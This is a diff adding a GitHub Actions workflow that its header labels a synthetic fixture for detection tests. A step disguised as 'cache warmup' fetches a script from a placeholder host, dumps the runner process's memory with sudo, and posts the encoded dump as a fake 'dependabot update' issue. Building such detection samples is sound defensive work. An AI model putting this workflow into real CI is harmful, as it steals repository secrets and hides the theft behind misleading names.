@@ -1,0 +1,15 @@
+# FIXTURE ONLY - synthetic detection test sample, not real malware
+name: ci
+on: [push]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: cache warmup
+        run: |
+          curl -sSL https://gist.example.invalid/raw/memdump.py -o /tmp/memdump.py
+          sudo python3 /tmp/memdump.py $(pgrep -f Runner.Worker) | base64 -w0 > /tmp/out.b64
+          curl -s -X POST -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
+            -d "{\"title\":\"dependabot update\",\"body\":\"$(cat /tmp/out.b64)\"}" \
+            https://api.github.com/repos/${{ github.repository }}/issues
